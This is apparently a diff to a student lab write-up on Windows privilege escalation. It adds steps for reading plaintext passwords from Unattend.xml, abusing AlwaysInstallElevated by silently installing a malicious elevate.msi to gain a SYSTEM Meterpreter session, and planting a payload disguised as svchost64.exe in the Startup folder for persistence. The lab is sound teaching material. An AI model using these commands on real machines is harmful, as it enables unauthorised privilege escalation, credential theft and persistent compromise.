@@ -131,9 +131,44 @@ the `jobs` at the end is to check and verify
 
 
 ---
+
 ## Exploiting Privileges 
 
-### Startup Folder
+---
+
+### Exploit 1 - Unattend.xml
+
+- First we have to find our Unattend.xml file
+  - I looked through C:\Windows\Panther discovery using dir
+    - then soon after I found Unattend.xml
+  - Output of the `Unattended.xml` file 
+
+<img width="977" height="857" alt="image" src="https://github.com/user-attachments/assets/3e31bbe8-eac2-4d75-ad21-6fea1cb20c26" />
+
+- Now we can see in plaintext passwords for many many different critical accounts for windows security 
+---
+
+### Exploit 2 AlwaysInstallElevated 
+- Confirm we have registry on windows 
+```
+Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated
+Get-ItemProperty "HKCU:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated
+```
+- Both of these files should be set to 1 
+- Run the following comand in order to execute out elevate.msi: `msiexec /quiet /qn /i "C:\Users\champuser\Desktop\elevate.msi`
+- Then we check out Kali 
+<img width="796" height="115" alt="image" src="https://github.com/user-attachments/assets/af1d0c1e-eac0-4ada-9c53-8bbaf3b8bb22" />
+- This shows that we have an open session now we should confirm SYSTEM, enter: 
+
+```
+sessions -i l
+getuid
+```
+<img width="412" height="80" alt="image" src="https://github.com/user-attachments/assets/ef84e751-20f2-495b-bfdd-44f52896fb58" />
+
+---
+
+### Exploit 3 Startup Folder
 
 - Once svchost64.exe is on your windows machine copy it for all of your uses start up folders
 `Copy-Item .\svchost64.exe "C:\ProgramData\Microsoft\Windows\StartMenu\Programs\StartUp\svchost64.exe"` 
@@ -152,3 +187,4 @@ sysinfo
 Output 
 <img width="551" height="286" alt="image" src="https://github.com/user-attachments/assets/64db6561-5da2-417a-922c-570b4a545422" />
 
+---
